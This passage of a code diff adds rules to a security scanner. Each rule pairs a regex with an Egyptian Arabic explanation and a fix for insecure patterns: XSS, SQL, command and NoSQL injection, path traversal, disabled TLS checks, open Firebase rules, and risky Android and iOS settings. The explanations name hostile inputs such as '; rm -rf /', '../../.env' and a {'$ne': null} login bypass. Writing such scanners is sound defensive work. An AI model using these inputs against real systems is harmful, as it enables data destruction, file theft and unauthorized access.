+      files: /\.(m?js|cjs|ts)$/i, re: /\b(mathjs|math|vm|safeEval|staticEval)\.(eval|evaluate|runInNewContext|runInThisContext|runInContext)\s*\(\s*req\./ },
+    { id: 'new-function', cat: 'web', sev: 'medium',
+      title: 'new Function بتحوّل نص لكود',
+      why: 'نفس خطورة eval: أي مدخلات من اليوزر توصل هنا تتنفذ ككود.',
+      fix: 'استبدلها بدالة عادية أو جدول قرارات (lookup object).',
+      files: R.web, re: /new\s+Function\s*\(/ },
+    { id: 'timer-string', cat: 'web', sev: 'medium',
+      title: 'setTimeout / setInterval بنص بدل دالة',
+      why: 'النص بيتنفذ زي eval بالظبط.',
+      fix: 'مرّر دالة: setTimeout(() => doThing(), 500)',
+      files: R.web, re: /\bset(Timeout|Interval)\s*\(\s*["'`]/ },
+    { id: 'inner-html', cat: 'web', sev: 'medium',
+      title: 'innerHTML بقيمة متغيرة (احتمال XSS)',
+      why: 'لو القيمة فيها بيانات من اليوزر أو من قاعدة البيانات، أي حد يقدر يحط <script> أو <img onerror> ويسرق جلسات الزوار.',
+      fix: 'لو بتعرض نص استخدم textContent. لو محتاج HTML فعلًا، نضّفه الأول بـ DOMPurify.sanitize().',
+      files: R.web, re: /\.(innerHTML|outerHTML)\s*(\+?=)\s*(.+)$/,
+      when: m => {
+        const rhs = m[3].trim().replace(/;\s*$/, '');
+        if (/^(["'])[^"'`]*\1$/.test(rhs) || /^`[^`$]*`$/.test(rhs) || /^(""|''|``)$/.test(rhs)) return false;
+        if (/DOMPurify|sanitize|escapeHtml|escape\(|esc\(/i.test(rhs)) return false;
+        return /location|search|hash|params|query|input|\.value|prompt|message|comment|name|data|res(ponse)?\b|json|user/i.test(rhs) ? 'high' : 'medium';
+      },
+      fix_: { safe: false, note: 'غيّرتها لـ textContent — لو كنت قاصد تعرض HTML (تاجات) راجع الشكل بعد الإصلاح.',
+        to: (m, line) => /</.test(m[3]) || /\+=/.test(m[2]) ? null : line.replace(/\.(innerHTML|outerHTML)(\s*=)/, '.textContent$2') } },
+    { id: 'insert-html', cat: 'web', sev: 'medium',
+      title: 'insertAdjacentHTML / document.write بقيمة متغيرة',
+      why: 'نفس خطر innerHTML: أي بيانات خارجية تتحقن ككود في الصفحة.',
+      fix: 'ابني العناصر بـ createElement و textContent، أو نضّف القيمة بـ DOMPurify.',
+      files: R.web, re: /(insertAdjacentHTML\s*\([^,]+,|document\.write(ln)?\s*\()\s*([^)]*)/,
+      when: m => !/^\s*(["'])[^"'`]*\1\s*\)?\s*;?\s*$/.test(m[3]) && !/DOMPurify|sanitize|escape/i.test(m[3]) },
+    { id: 'react-dangerous', cat: 'web', sev: 'medium',
+      title: 'dangerouslySetInnerHTML / v-html من غير تنضيف',
+      why: 'React و Vue بيحموك من XSS أوتوماتيك، والخاصية دي بتلغي الحماية دي.',
+      fix: 'نضّف المحتوى: { __html: DOMPurify.sanitize(html) } أو اعرضه كنص عادي.',
+      files: R.web, re: /dangerouslySetInnerHTML\s*=\s*\{\{\s*__html\s*:\s*(?!\s*(DOMPurify|sanitize))|\sv-html\s*=\s*["'](?!\s*(sanitize|\$sanitize))/ },
+    { id: 'postmessage-star', cat: 'web', sev: 'medium',
+      title: 'postMessage بيبعت لأي موقع ("*")',
+      why: 'أي موقع فاتح صفحتك في iframe أو popup يستقبل الرسالة ويقرا البيانات اللي فيها.',
+      fix: 'حدد الدومين المستقبل: win.postMessage(data, "https://your-domain.com")',
+      files: R.web, re: /\.postMessage\s*\(.*,\s*["']\*["']\s*\)/,
+      fix_: { safe: false, note: 'حطيت window.location.origin — لو بتبعت لدومين تاني اكتبه بدلها.',
+        to: (m, line) => line.replace(/,\s*["']\*["']\s*\)/, ', window.location.origin)') } },
+    { id: 'message-origin', cat: 'web', sev: 'medium',
+      title: 'استقبال postMessage من غير التأكد من المصدر',
+      why: 'أي موقع يقدر يبعت رسائل مزيفة لصفحتك وينفذ أوامر باسم اليوزر.',
+      fix: 'في أول الـ handler: if (event.origin !== "https://your-domain.com") return;',
+      files: R.web, re: /addEventListener\s*\(\s*["']message["']/,
+      when: (m, line, ctx) => !/\.origin\b/.test(ctx.text) },
+    { id: 'storage-token', cat: 'web', sev: 'medium',
+      title: 'توكن أو باسورد متخزن في localStorage',
+      why: 'أي ثغرة XSS في الموقع تقدر تقرا localStorage كله وتسرق جلسة اليوزر.',
+      fix: 'خزّن جلسة الدخول في Cookie بخاصية HttpOnly و Secure من السيرفر، ومتخزنش باسوردات على الجهاز أبدًا.',
+      files: R.web, re: /(local|session)Storage\.setItem\s*\(\s*["'`][^"'`]*(token|jwt|auth|password|passwd|secret|session)/i,
+      when: m => /password|passwd/i.test(m[2]) ? 'high' : 'medium' },
+    { id: 'weak-random', cat: 'web', sev: 'medium',
+      title: 'Math.random لتوليد كود أو توكن',
+      why: 'Math.random مش عشوائي فعلًا وممكن يتوقع، فأكواد التحقق والتوكنات تبقى قابلة للتخمين.',
+      fix: 'استخدم crypto.getRandomValues() في المتصفح أو crypto.randomBytes() / crypto.randomInt() في Node.',
+      files: R.code, re: /Math\.random\s*\(\s*\)/,
+      when: (m, line) => /token|secret|otp|password|passwd|salt|nonce|session|verif|reset|coupon|invite/i.test(line) },
+    { id: 'http-url', cat: 'web', sev: 'low',
+      title: 'اتصال بـ http من غير تشفير',
+      why: 'أي حد على نفس الشبكة (واي فاي كافيه مثلًا) يقدر يقرا أو يعدّل البيانات اللي رايحة وجاية.',
+      fix: 'استخدم https:// — وتأكد إن السيرفر شغال بشهادة SSL.',
+      files: /\.(m?js|cjs|jsx|ts|tsx|vue|svelte|html?|php|py|java|kt|swift|m|dart)$/i,
+      re: /["'`(]http:\/\/(?!localhost|127\.|0\.0\.0\.0|10\.|192\.168\.|172\.(1[6-9]|2\d|3[01])\.|\[::1\]|www\.w3\.org|w3\.org|schemas\.|ns\.adobe|purl\.org|xmlpull|apache\.org\/licenses|www\.apache\.org|example\.|[\w.-]*\.local\b|[\w.-]*\.test\b)[\w.-]+/i,
+      when: (m, line, ctx) => /xmlns|DOCTYPE|license|@see|\* |^\s*\/\//i.test(line) ? false : (R.mobile.test(ctx.path) ? 'medium' : 'low'),
+      fix_: { safe: false, note: 'غيّرتها لـ https — اتأكد إن الدومين ده بيدعم https قبل ما تعمل Merge.',
+        to: (m, line) => line.replace(/(["'`(])http:\/\/(?!localhost|127\.|10\.|192\.168\.)/, '$1https://') } },
+
+    /* ===== باك إند ===== */
+    { id: 'sql-injection', cat: 'backend', sev: 'high',
+      title: 'استعلام SQL متكوّن بدمج نصوص (SQL Injection)',
+      why: 'المهاجم يقدر يكتب في الخانة كود SQL يقرا كل الجداول أو يمسحها أو يدخل كأدمن من غير باسورد.',
+      fix: 'استخدم Prepared Statements: db.query("SELECT * FROM users WHERE id = ?", [id]) — ومتدمجش مدخلات في نص الاستعلام أبدًا.',
+      files: /\.(m?js|cjs|ts|php\d?|py|java|kt|dart|rb|go|cs)$/i,
+      re: /\b(SELECT\s.+\sFROM|INSERT\s+INTO|UPDATE\s+\w+\s+SET|DELETE\s+FROM)\b[^;]*?(["'`]\s*(\+|\.)\s*\$?[\w$]|\$\{[^}]+\}|\$_(GET|POST|REQUEST|COOKIE)|\{\s*\w+\s*\}["']|%s["']\s*%|["']\s*\.\s*\$\w+|\$\w+[^?]*["'])/i,
+      when: (m, line, ctx) => {
+        if (R.py.test(ctx.path) && /\{\s*\w+\s*\}/.test(m[0]) && !/\bf["']/.test(line)) return false;
+        if (R.dart.test(ctx.path) && !/\$\{?\w/.test(m[0])) return false;
+        return /\$_(GET|POST|REQUEST|COOKIE)|req\.(query|body|params)|request\.(args|form|GET|POST)/.test(line) ? 'critical' : 'high';
+      } },
+    { id: 'cmd-injection', cat: 'backend', sev: 'critical',
+      title: 'تشغيل أوامر نظام بمدخلات متغيرة (Command Injection)',
+      why: 'لو المتغير جاي من اليوزر، المهاجم يضيف ; rm -rf / أو يفتح Shell على سيرفرك.',
+      fix: 'استخدم execFile / spawn مع مصفوفة arguments، أو subprocess.run([...]) من غير shell=True، ومتدمجش نصوص في الأمر.',
+      files: /\.(m?js|cjs|ts|py|php\d?|rb)$/i,
+      re: /\b(exec|execSync)\s*\(\s*(`[^`]*\$\{|[^)]*\+\s*[\w$])|\bos\.system\s*\(\s*(f["']|[^)]*[+%])|\bsubprocess\.\w+\([^)]*shell\s*=\s*True|\b(system|exec|shell_exec|passthru|popen|proc_open)\s*\([^)]*\$_(GET|POST|REQUEST|COOKIE)/,
+      when: (m, line, ctx) => {
+        if (/^(exec|execSync)$/.test(m[1] || '') && !/child_process|shelljs/.test(ctx.text)) return false;
+        if (/shell\s*=\s*True/.test(m[0]) && !/f["']|\+|%|format\(/.test(line)) return 'medium';
+        return 'critical';
+      } },
+    { id: 'php-eval', cat: 'backend', sev: 'critical',
+      title: 'PHP بينفذ أو بيعمل include لمدخلات اليوزر',
+      why: 'المهاجم يشغّل كود PHP على سيرفرك أو يقرا ملفات زي config.php.',
+      fix: 'متستخدمش eval خالص، وفي include استخدم قائمة ملفات مسموحة (whitelist).',
+      files: R.php, re: /\b(eval|assert|create_function)\s*\(\s*\$|\b(include|require)(_once)?\s*\(?\s*[^;]*\$_(GET|POST|REQUEST|COOKIE)/ },
+    { id: 'php-xss', cat: 'backend', sev: 'high',
+      title: 'طباعة مدخلات اليوزر مباشرة في الصفحة (XSS)',
+      why: 'أي حد يبعت لينك فيه <script> ويسرق كوكيز الزوار أو الأدمن.',
+      fix: 'echo htmlspecialchars($_GET["x"], ENT_QUOTES, "UTF-8");',
+      files: R.php, re: /\b(echo|print)\b[^;]*\$_(GET|POST|REQUEST|COOKIE)/,
+      when: (m, line) => !/htmlspecialchars|htmlentities|intval|\(int\)|filter_var|strip_tags/.test(line) },
+    { id: 'unsafe-deserialize', cat: 'backend', sev: 'high',
+      title: 'فك بيانات بطريقة غير آمنة (Deserialization)',
+      why: 'pickle و yaml.load و unserialize ممكن ينفذوا كود لو البيانات جاية من برّه.',
+      fix: 'استخدم json أو yaml.safe_load، ومتعملش unserialize لمدخلات يوزر.',
+      files: /\.(py|php\d?|m?js|cjs|ts)$/i,
+      re: /\bserialize\.unserialize\s*\(|\bpickle\.loads?\s*\(|\byaml\.load\s*\((?![^)]*(SafeLoader|CSafeLoader|BaseLoader))|\bunserialize\s*\(\s*\$_(GET|POST|REQUEST|COOKIE)/,
+      fix_: { safe: true, to: (m, line) => /yaml\.load\s*\(/.test(m[0]) && !/Loader\s*=/.test(line) ? line.replace(/\byaml\.load\s*\(/, 'yaml.safe_load(') : null } },
+    { id: 'py-eval', cat: 'backend', sev: 'high',
+      title: 'Python eval / exec',
+      why: 'أي نص يوصل للدالة دي يتنفذ ككود Python على السيرفر.',
+      fix: 'استخدم ast.literal_eval للقيم البسيطة أو json.loads.',
+      files: R.py, re: /(^|[^.\w])(eval|exec)\s*\(/,
+      when: (m, line) => !/literal_eval/.test(line) },
+    { id: 'tls-off', cat: 'backend', sev: 'high',
+      title: 'التحقق من شهادة SSL مقفول',
+      why: 'الاتصال "مشفر" بالاسم بس — أي حد في النص يقدر يعمل نفسه السيرفر ويقرا كل حاجة (Man-in-the-Middle).',
+      fix: 'شيل الإعداد ده، ولو السيرفر عنده شهادة خاصة ضيفها كـ CA بدل ما تقفل التحقق.',
+      files: R.code, re: /rejectUnauthorized\s*:\s*false|NODE_TLS_REJECT_UNAUTHORIZED\s*=\s*["']?0|\bverify\s*=\s*False\b|CURLOPT_SSL_VERIFYPEER\s*,\s*(false|0)/,
+      fix_: { safe: true, to: (m, line) => line
+        .replace(/rejectUnauthorized\s*:\s*false/, 'rejectUnauthorized: true')
+        .replace(/NODE_TLS_REJECT_UNAUTHORIZED\s*=\s*(["']?)0\1/, 'NODE_TLS_REJECT_UNAUTHORIZED = $11$1')
+        .replace(/\bverify\s*=\s*False\b/, 'verify=True')
+        .replace(/(CURLOPT_SSL_VERIFYPEER\s*,\s*)(false|0)/, '$1true') } },
+    { id: 'debug-on', cat: 'backend', sev: 'medium',
+      title: 'وضع الـ Debug شغال في الكود',
+      why: 'صفحات الأخطاء بتكشف الكود والمسارات والإعدادات، وفي Flask بتفتح console ينفّذ أي كود.',
+      fix: 'خلّي الـ debug يتحدد من متغير بيئة ويكون مقفول في الإنتاج.',
+      files: R.py, re: /\.run\s*\([^)]*debug\s*=\s*True|^\s*DEBUG\s*=\s*True\b/,
+      fix_: { safe: true, to: (m, line) => line.replace(/debug\s*=\s*True/, 'debug=False').replace(/^(\s*DEBUG\s*=\s*)True\b/, '$1False') } },
+    { id: 'path-traversal', cat: 'backend', sev: 'high',
+      title: 'قراءة ملف بمسار جاي من اليوزر (Path Traversal)',
+      why: 'المهاجم يبعت ../../.env ويقرا أي ملف على السيرفر.',
+      fix: 'استخدم path.basename() واتأكد إن المسار النهائي جوه الفولدر المسموح.',
+      files: /\.(m?js|cjs|ts|py|php\d?)$/i,
+      re: /(readFile(Sync)?|createReadStream|sendFile|download|open|file_get_contents|fopen|readfile)\s*\([^)]*(req\.(query|params|body)|request\.(args|form|GET)|\$_(GET|POST|REQUEST))/ },
+    { id: 'open-redirect', cat: 'backend', sev: 'medium',
+      title: 'تحويل لأي رابط جاي من اليوزر (Open Redirect)',
+      why: 'يتستخدم في التصيد: لينك شكله من موقعك بيودّي على موقع مزيف.',
+      fix: 'اسمح بالتحويل لمسارات داخلية بس (تبدأ بـ / ومش //).',
+      files: /\.(m?js|cjs|ts|py|php\d?)$/i,
+      re: /(res\.redirect|redirect)\s*\(\s*(req\.(query|params|body)|request\.args)|header\s*\(\s*["']Location:\s*["']?\s*\.\s*\$_(GET|REQUEST)/ },
+    { id: 'nosql-injection', cat: 'backend', sev: 'high',
+      title: 'استعلام MongoDB بكائن جاي من اليوزر مباشرة',
+      why: 'المهاجم يبعت {"$ne": null} مكان الباسورد ويدخل من غير ما يعرفه.',
+      fix: 'حوّل القيم لنص String(req.body.email) أو استخدم مكتبة validation زي zod.',
+      files: /\.(m?js|cjs|ts)$/i, re: /\.(find|findOne|updateOne|deleteOne|deleteMany|updateMany)\s*\(\s*req\.(body|query)\s*[,)]/ },
+    { id: 'cors-creds', cat: 'backend', sev: 'high',
+      title: 'CORS مفتوح لكل المواقع مع الكوكيز',
+      why: 'أي موقع يقدر يبعت طلبات باسم اليوزر المسجّل ويقرا الرد.',
+      fix: 'حدد الدومينات المسموحة: cors({ origin: ["https://your-domain.com"], credentials: true })',
+      files: /\.(m?js|cjs|ts|py|php\d?)$/i,
+      mre: /origin\s*:\s*(["']\*["']|true)[\s\S]{0,120}?credentials\s*:\s*true|credentials\s*:\s*true[\s\S]{0,120}?origin\s*:\s*(["']\*["']|true)/g },
+    { id: 'jwt-none', cat: 'backend', sev: 'critical',
+      title: 'JWT بيقبل خوارزمية none',
+      why: 'أي حد يعمل توكن من غير توقيع خالص والسيرفر يصدّقه.',
+      fix: 'حدد الخوارزمية: jwt.verify(token, secret, { algorithms: ["HS256"] })',
+      files: R.code, re: /algorithms\s*:\s*\[[^\]]*["']none["']/i },
+    { id: 'cookie-flags', cat: 'backend', sev: 'medium',
+      title: 'كوكي من غير حماية HttpOnly / Secure',
+      why: 'من غير HttpOnly أي سكريبت (XSS) يقرا الكوكي، ومن غير Secure بتتبعت على http.',
+      fix: 'httpOnly: true, secure: true, sameSite: "lax"',
+      files: /\.(m?js|cjs|ts)$/i, re: /\b(httpOnly|secure)\s*:\s*false\b/,
+      fix_: { safe: true, to: (m, line) => line.replace(/\b(httpOnly|secure)(\s*:\s*)false\b/g, '$1$2true') } },
+    { id: 'weak-hash', cat: 'backend', sev: 'medium',
+      title: 'تشفير باسوردات بـ MD5 أو SHA1',
+      why: 'MD5 و SHA1 بيتكسروا في ثواني بجداول جاهزة — لو الداتابيز اتسربت كل الباسوردات تبان.',
+      fix: 'استخدم bcrypt أو argon2 للباسوردات (password_hash في PHP).',
+      files: R.code, re: /createHash\s*\(\s*["'](md5|sha1)["']|\b(md5|sha1)\s*\(\s*\$|hashlib\.(md5|sha1)\s*\(|MessageDigest\.getInstance\s*\(\s*"(MD5|SHA-?1)"/i,
+      when: (m, line) => /pass|pwd|secret|token|auth/i.test(line) ? 'high' : 'low' },
+    { id: 'weak-cipher', cat: 'backend', sev: 'medium',
+      title: 'تشفير ضعيف (DES / ECB / RC4)',
+      why: 'الأنواع دي بتتكسر أو بتكشف شكل البيانات حتى وهي متشفرة.',
+      fix: 'استخدم AES/GCM/NoPadding مع IV عشوائي جديد لكل رسالة.',
+      files: R.code, re: /Cipher\.getInstance\s*\(\s*"(DES|DESede|RC4|AES"|AES\/ECB)|createCipheriv?\s*\(\s*["'](des|rc4|aes-\d+-ecb)/i },
+    { id: 'hardcoded-iv', cat: 'backend', sev: 'high',
+      title: 'مفتاح تشفير ثابت مكتوب في الكود',
+      why: 'أي حد يفك التطبيق ياخد المفتاح ويفك كل البيانات المتشفرة.',
+      fix: 'خزّن المفاتيح في Android Keystore / iOS Keychain أو على السيرفر.',
+      files: R.code, re: /new\s+SecretKeySpec\s*\(\s*"[^"]+"\s*\.getBytes|SecretKeySpec\s*\(\s*"[^"]{8,}"/ },
+
+    /* ===== Firebase ===== */
+    { id: 'fs-open-write', cat: 'firebase', sev: 'critical',
+      title: 'Firestore / Storage: الكتابة مفتوحة لأي حد',
+      why: 'أي حد في العالم (من غير تسجيل دخول) يقدر يمسح أو يعدّل كل الداتا أو يرفع ملفات على حسابك.',
+      fix: 'اقفل الكتابة على الأقل للمستخدمين المسجلين، والأحسن تحدد مين صاحب كل document.',
+      files: R.rules, re: /allow\s+(?=[^:;]*\b(write|create|update|delete)\b)[\w\s,]+:\s*if\s+true\s*;|allow\s+(?=[^:;]*\b(write|create|update|delete)\b)[\w\s,]+;/,
+      fix_: { safe: true, note: 'الكتابة بقت للمسجلين بس — لو في صفحة بتكتب من غير تسجيل دخول (زي طلب من الطاولة) فعّل Anonymous Auth.',
+        to: (m, line) => line.replace(/:\s*if\s+true\s*;/, ': if request.auth != null;').replace(/^(\s*allow\s+[\w\s,]+?)\s*;/, '$1: if request.auth != null;') } },
+    { id: 'fs-open-read', cat: 'firebase', sev: 'medium',
+      title: 'Firestore / Storage: القراءة مفتوحة لأي حد',
+      why: 'مقبول لو الداتا عامة فعلًا (منيو، منتجات). خطر لو فيها أرقام تليفونات أو طلبات أو بيانات عملاء.',
+      fix: 'سيبها مفتوحة للـ collections العامة بس، واقفل الباقي بـ request.auth.',
+      files: R.rules, re: /allow\s+(read|get|list)(\s*,\s*(read|get|list))*\s*:\s*if\s+true\s*;/,
+      when: (m, line, ctx) => /match\s+\/\{document=\*\*\}/.test(ctx.text.slice(Math.max(0, ctx.offset - 400), ctx.offset)) ? 'high' : 'medium' },
+    { id: 'fs-test-mode', cat: 'firebase', sev: 'high',
+      title: 'Firebase شغال بقواعد "وضع الاختبار" بتاريخ',
+      why: 'لحد التاريخ ده الداتا مفتوحة لأي حد، وبعده التطبيق هيقف فجأة.',
+      fix: 'استبدل شرط التاريخ بـ request.auth != null وقواعد لكل collection.',
+      files: R.rules, re: /if\s+request\.time\s*<\s*timestamp\.date\([^)]*\)\s*;/,
+      fix_: { safe: false, note: 'الشرط بقى للمسجلين بس — جرّب التطبيق بعدها.', to: (m, line) => line.replace(/if\s+request\.time\s*<\s*timestamp\.date\([^)]*\)\s*;/, 'if request.auth != null;') } },
+    { id: 'fs-any-user', cat: 'firebase', sev: 'medium',
+      title: 'أي مستخدم مسجّل يقدر يعدّل كل الداتا',
+      why: 'أي حد يعمل حساب في تطبيقك يقدر يمسح أو يعدّل داتا الناس التانية.',
+      fix: 'اربط كل document بصاحبه: allow write: if request.auth.uid == userId;',
+      files: R.rules, mre: /match\s+\/\{document=\*\*\}\s*\{\s*allow\s+[\w\s,]*\b(write|update|delete)\b[\w\s,]*:\s*if\s+request\.auth\s*!=\s*null\s*;/g },
+    { id: 'rtdb-open', cat: 'firebase', sev: 'critical',
+      title: 'Realtime Database مفتوحة',
+      why: 'أي حد يعرف رابط المشروع يقرا أو يكتب على الداتابيز كلها.',
+      fix: '".write": "auth != null" ودي أقل حاجة — والأحسن قواعد لكل مسار.',
+      files: R.rtdb, mre: /"\.(read|write)"\s*:\s*(true|"true")/g,
+      when: m => m[1] === 'write' ? 'critical' : 'medium',
+      fix_: { safe: true, mto: m => m[1] === 'write' ? '".write": "auth != null"' : null } },
+
+    /* ===== Android ===== */
+    { id: 'android-debuggable', cat: 'android', sev: 'high',
+      title: 'التطبيق debuggable في الـ Manifest',
+      why: 'أي حد يقدر يوصّل debugger بالتطبيق على موبايله ويقرا الذاكرة والتوكنات ويغيّر سلوكه.',
+      fix: 'امسح السطر — Gradle بيظبطه أوتوماتيك حسب نوع البيلد.',
+      files: R.manifest, re: /android:debuggable\s*=\s*"true"/,
+      fix_: { safe: true, to: (m, line) => line.replace(/android:debuggable\s*=\s*"true"/, 'android:debuggable="false"') } },
+    { id: 'android-backup', cat: 'android', sev: 'low',
+      title: 'allowBackup مفعّل',
+      why: 'بيانات التطبيق (والتوكنات اللي فيها) ممكن تتسحب بـ adb backup من موبايل مفتوح.',
+      fix: 'android:allowBackup="false" أو حدد ملفات الباك أب بـ dataExtractionRules.',
+      files: R.manifest, re: /android:allowBackup\s*=\s*"true"/,
+      fix_: { safe: true, to: (m, line) => line.replace(/android:allowBackup\s*=\s*"true"/, 'android:allowBackup="false"') } },
+    { id: 'android-cleartext', cat: 'android', sev: 'medium',
+      title: 'التطبيق مسموح له يتصل بـ http',
+      why: 'أي بيانات (تسجيل دخول، طلبات) ممكن تتقري على شبكة الواي فاي.',
+      fix: 'اقفلها واستخدم https لكل الـ APIs.',
+      files: R.xml, re: /android:usesCleartextTraffic\s*=\s*"true"|cleartextTrafficPermitted\s*=\s*"true"/,
+      fix_: { safe: false, note: 'لو التطبيق بيكلم سيرفر http هيقف — اتأكد إن كل الروابط https.',
+        to: (m, line) => line.replace(/(usesCleartextTraffic|cleartextTrafficPermitted)\s*=\s*"true"/, '$1="false"') } },
+    { id: 'android-user-ca', cat: 'android', sev: 'medium',
+      title: 'التطبيق بيثق في شهادات اليوزر',
+      why: 'سهل جدًا حد يركّب شهادة على الموبايل ويتجسس على كل اتصالات التطبيق.',
+      fix: 'خلّي <certificates src="user"/> جوه <debug-overrides> بس.',
+      files: R.xml, re: /<certificates\s+src\s*=\s*"user"/,
+      when: (m, line, ctx) => !/<debug-overrides>[\s\S]*<certificates\s+src\s*=\s*"user"[\s\S]*<\/debug-overrides>/.test(ctx.text) },
+    { id: 'android-exported', cat: 'android', sev: 'medium',
+      title: 'مكوّن Android مفتوح لأي تطبيق تاني (exported)',
+      why: 'أي تطبيق على الموبايل يقدر يشغّل الـ Activity/Service/Receiver ده ويبعتله بيانات أو يقرا من الـ Provider.',
+      fix: 'لو مش محتاج تطبيقات تانية تفتحه خليه android:exported="false"، أو ضيف android:permission.',
+      files: R.manifest, mre: /<(activity|activity-alias|service|receiver|provider)\b[^>]*android:exported\s*=\s*"true"[^>]*>/g,
+      when: (m, line, ctx) => {
+        if (/android:permission\s*=/.test(m[0])) return false;
+        const tag = m[1];
+        const body = ctx.text.slice(ctx.offset, ctx.offset + 1500).split(new RegExp('</' + tag + '>'))[0];
+        if (/android\.intent\.action\.MAIN|android\.intent\.category\.BROWSABLE|BIND_|FirebaseMessagingService|com\.google\.firebase|androidx\.|FileProvider/.test(body + m[0])) return false;
+        return tag === 'provider' ? 'high' : tag === 'activity' ? 'low' : 'medium';
+      } },
+    { id: 'webview-js-bridge', cat: 'android', sev: 'high',
+      title: 'WebView فيه addJavascriptInterface',
+      why: 'أي صفحة تتفتح في الـ WebView (حتى إعلان) تقدر تنادي كود Java/Kotlin بتاعك.',
+      fix: 'افتح جوه الـ WebView روابطك بس، وحط @JavascriptInterface على أقل عدد دوال.',
+      files: R.jvm, re: /\.addJavascriptInterface\s*\(/ },
+    { id: 'webview-file', cat: 'android', sev: 'high',
+      title: 'WebView مسموح له يقرا ملفات الجهاز',
+      why: 'صفحة خبيثة تقدر تقرا ملفات التطبيق الخاصة (داتابيز، توكنات) وتبعتها برّه.',
+      fix: 'خليهم false، واستخدم WebViewAssetLoader لو محتاج ملفات محلية.',
+      files: R.jvm, re: /(setAllowFileAccess|setAllowFileAccessFromFileURLs|setAllowUniversalAccessFromFileURLs|setAllowContentAccess)\s*\(\s*true\s*\)|\b(allowFileAccess|allowFileAccessFromFileURLs|allowUniversalAccessFromFileURLs)\s*=\s*true\b/,
+      fix_: { safe: true, to: (m, line) => line.replace(/(setAllow\w+\s*\(\s*)true(\s*\))/, '$1false$2').replace(/\b(allow\w+Access\w*)(\s*=\s*)true\b/, '$1$2false') } },
+    { id: 'ssl-proceed', cat: 'android', sev: 'critical',
+      title: 'WebView بيتجاهل أخطاء شهادة SSL',
+      why: 'handler.proceed() معناها "كمّل حتى لو الشهادة مزورة" — باب مفتوح للتجسس الكامل. وجوجل بلاي بترفض التطبيق بسببها.',
+      fix: 'استخدم handler.cancel() ووضّح لليوزر إن الاتصال مش آمن.',
+      files: R.jvm, re: /\b(handler|h)\s*\??\.proceed\s*\(\s*\)/,
+      when: (m, line, ctx) => /onReceivedSslError/.test(ctx.text),
+      fix_: { safe: true, to: (m, line) => line.replace(/\.proceed\s*\(\s*\)/, '.cancel()') } },
+    { id: 'trust-all', cat: 'android', sev: 'critical',
+      title: 'TrustManager بيقبل أي شهادة',
+      why: 'التشفير ملوش لازمة — أي حد يعمل شهادة مزورة ويقرا كل اتصالات التطبيق.',
+      fix: 'امسح الـ TrustManager المخصوص واستخدم الافتراضي، ولو محتاج Pinning استخدم network_security_config.',
+      files: R.jvm, re: /checkServerTrusted\s*\([^)]*\)\s*(:\s*Unit\s*)?(\{\s*\}|=\s*Unit|\{\s*\/\/[^\n]*\}|\{\s*return\s*;?\s*\})/ },
+    { id: 'hostname-all', cat: 'android', sev: 'critical',
+      title: 'HostnameVerifier بيوافق على أي دومين',
+      why: 'شهادة أي موقع هتتقبل كأنها شهادة سيرفرك.',
+      fix: 'امسح الـ HostnameVerifier المخصوص.',
+      files: R.jvm, re: /ALLOW_ALL_HOSTNAME_VERIFIER|AllowAllHostnameVerifier|(hostnameVerifier|HostnameVerifier)\s*[({][^;]{0,80}(->\s*true|return\s+true|\{\s*_\s*,\s*_\s*->\s*true)/ },
+    { id: 'world-readable', cat: 'android', sev: 'high',
+      title: 'ملفات مكشوفة لكل التطبيقات (MODE_WORLD_READABLE)',
+      why: 'أي تطبيق تاني على الموبايل يقرا أو يعدّل الملف.',
+      fix: 'استخدم Context.MODE_PRIVATE.',
+      files: R.jvm, re: /MODE_WORLD_(READABLE|WRITEABLE)/,
+      fix_: { safe: true, to: (m, line) => line.replace(/MODE_WORLD_(READABLE|WRITEABLE)/g, 'MODE_PRIVATE') } },
+    { id: 'android-prefs-secret', cat: 'android', sev: 'medium',
+      title: 'توكن أو باسورد في SharedPreferences عادي',
+      why: 'الملف بيتخزن كنص عادي، وعلى أي موبايل معمول له روت بيتقري بسهولة.',
+      fix: 'استخدم EncryptedSharedPreferences أو DataStore مع Android Keystore.',
+      files: R.jvm, re: /\.putString\s*\(\s*["'][^"']*(token|password|passwd|secret|pin|otp)/i },
+    { id: 'android-log-secret', cat: 'android', sev: 'medium',
+      title: 'طباعة بيانات حساسة في Logcat',
+      why: 'أي حد يوصّل الموبايل بالكمبيوتر يشوف الـ Logs.',
+      fix: 'امسح السطر أو اطبع في الـ debug بس: if (BuildConfig.DEBUG).',
+      files: R.jvm, re: /\bLog\.[vdiwe]\s*\([^)]*(password|passwd|token|secret|otp|cvv|card)/i },
+    { id: 'signing-secret', cat: 'android', sev: 'high',
+      title: 'باسورد التوقيع (keystore) مكتوب في الريبو',
+      why: 'مع ملف الـ keystore أي حد يقدر يوقّع نسخة مزيفة من تطبيقك ويطلع كأنها تحديث رسمي.',
+      fix: 'حط key.properties في .gitignore واقرا الباسوردات من متغيرات بيئة.',
+      files: /(key\.properties|gradle\.properties|build\.gradle(\.kts)?)$/i,
+      re: /\b(storePassword|keyPassword)\b\s*[=:]?\s*["']?([^"'\s$]{4,})/,
+      when: m => !PLACEHOLDER.test(m[2]) && !/System\.getenv|project\.|keystoreProperties|properties\[|\(|android\.injected/.test(m[2]) },
+
+    /* ===== iOS ===== */
+    { id: 'ats-off', cat: 'ios', sev: 'high',
+      title: 'App Transport Security مقفول (NSAllowsArbitraryLoads)',
+      why: 'التطبيق مسموح له يتصل بـ http من غير تشفير بأي دومين، وأبل بتطلب تبرير وقت المراجعة.',
+      fix: 'خليها false، ولو دومين معيّن محتاج http ضيفه في NSExceptionDomains بس.',
+      files: R.plist, mre: /<key>(NSAllowsArbitraryLoads|NSAllowsArbitraryLoadsInWebContent|NSExceptionAllowsInsecureHTTPLoads)<\/key>\s*<true\s*\/>/g,
+      when: m => m[1] === 'NSExceptionAllowsInsecureHTTPLoads' ? 'medium' : 'high',
+      fix_: { safe: false, note: 'لو التطبيق بيكلم سيرفر http هيقف — حوّل الروابط لـ https.', mto: m => m[0].replace(/<true\s*\/>/, '<false/>') } },
+    { id: 'ios-defaults-secret', cat: 'ios', sev: 'medium',
+      title: 'توكن أو باسورد في UserDefaults',
+      why: 'UserDefaults ملف plist عادي مش متشفر، بيتقري من الباك أب أو من موبايل جيلبريك.',
+      fix: 'خزّنها في Keychain (مثلًا بمكتبة KeychainAccess).',
+      files: R.apple, re: /(UserDefaults|NSUserDefaults)[^;\n]*(set|setObject|setValue)[^;\n]*forKey:\s*@?"[^"]*(token|password|passwd|secret|pin|otp)/i },
+    { id: 'ios-uiwebview', cat: 'ios', sev: 'medium',
+      title: 'UIWebView قديم ومش آمن',
